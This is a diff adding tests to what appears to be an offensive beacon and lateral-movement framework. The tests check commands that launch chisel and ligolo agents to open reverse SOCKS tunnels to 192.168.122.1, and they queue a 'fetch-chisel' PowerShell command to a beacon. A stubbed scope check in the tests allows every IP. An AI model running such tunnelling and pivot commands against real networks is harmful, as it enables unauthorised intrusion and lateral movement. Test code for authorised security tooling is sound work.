@@ -79,6 +79,7 @@ def _run(monkeypatch, records, runner):
         round_interval_s=0,
         llm_enabled=False,
         platform="linux",
+        pivot_mode="listener",
     )
     return beacon_loop.run_beacon_loop(
         config,
@@ -107,3 +108,93 @@ def test_beacon_loop_pivot_runs_lateral_when_ready(monkeypatch):
     assert options["pivot_host"] == "192.168.56.10"
     assert options["pivot_port"] == 1080
     assert any("lateral chain started" in note for note in report.notes)
+
+
+def test_reverse_pivot_commands():
+    from modules.loop import reverse_pivot
+
+    chisel = reverse_pivot.chisel_command("192.168.122.1", 9090, 8080)
+    assert "chisel.exe" in chisel
+    assert "client 192.168.122.1:8080 R:socks" in chisel
+    ligolo = reverse_pivot.ligolo_command("192.168.122.1", 9090, 11601)
+    assert "ligolo-agent.exe" in ligolo
+    assert "-connect 192.168.122.1:11601" in ligolo
+
+
+def test_reverse_pivot_prefers_chisel(monkeypatch):
+    from modules.loop import reverse_pivot
+
+    started: list[str] = []
+
+    class _Handle:
+        tool = "chisel"
+        command = "cmd"
+        socks_host = "127.0.0.1"
+        socks_port = 1080
+
+        def ready(self):
+            return True
+
+        def cleanup(self):
+            pass
+
+    def fake_start(tool, host, **kwargs):
+        started.append(tool)
+        return _Handle()
+
+    monkeypatch.setattr(reverse_pivot, "available_tools", lambda: ["chisel", "ligolo"])
+    monkeypatch.setattr(reverse_pivot, "start", fake_start)
+    handle = reverse_pivot.start_with_fallback("192.168.122.1", wait=1, poll=0)
+    assert handle.ready()
+    assert started == ["chisel"]
+
+
+def test_beacon_loop_reverse_pivot_queues_and_runs(monkeypatch):
+    from modules.loop import reverse_pivot
+
+    class _Handle:
+        tool = "chisel"
+        command = "powershell fetch-chisel"
+        socks_host = "127.0.0.1"
+        socks_port = 1080
+
+        def ready(self):
+            return True
+
+        def cleanup(self):
+            pass
+
+    monkeypatch.setattr(reverse_pivot, "available_tools", lambda: ["chisel"])
+    monkeypatch.setattr(reverse_pivot, "start", lambda tool, host, **kwargs: _Handle())
+    queued: list[str] = []
+    calls: list[tuple[list[str], dict]] = []
+
+    monkeypatch.setattr(beacon_loop, "read_records", lambda *_a, **_k: _pivot_records(socks_ready=False))
+    monkeypatch.setattr(
+        beacon_loop,
+        "queue_beacon_command",
+        lambda cid, cmd, sessions_dir=None: queued.append(cmd) or True,
+    )
+    monkeypatch.setattr(beacon_loop, "_record_new_peers", lambda *_a, **_k: 0)
+    monkeypatch.setattr(beacon_loop, "_scope_predicate", lambda: (lambda _ip: True))
+    monkeypatch.setattr(beacon_loop, "_delivery_endpoint", lambda *_a, **_k: ("192.168.122.1", "4444"))
+    config = beacon_loop.BeaconLoopConfig(
+        client_id="beacon_192_168_56_10_4c7fb69777e2",
+        goal="lateral movement",
+        rounds=1,
+        round_interval_s=0,
+        llm_enabled=False,
+        platform="linux",
+        pivot_mode="reverse",
+    )
+    beacon_loop.run_beacon_loop(
+        config,
+        log=lambda _line: None,
+        sleep=lambda _s: None,
+        sessions_dir=Path("sessions"),
+        lateral_runner=lambda peers, options: calls.append((peers, options)),
+    )
+    assert "powershell fetch-chisel" in queued
+    assert calls
+    assert calls[0][1]["pivot_host"] == "127.0.0.1"
+    assert calls[0][1]["pivot_port"] == 1080
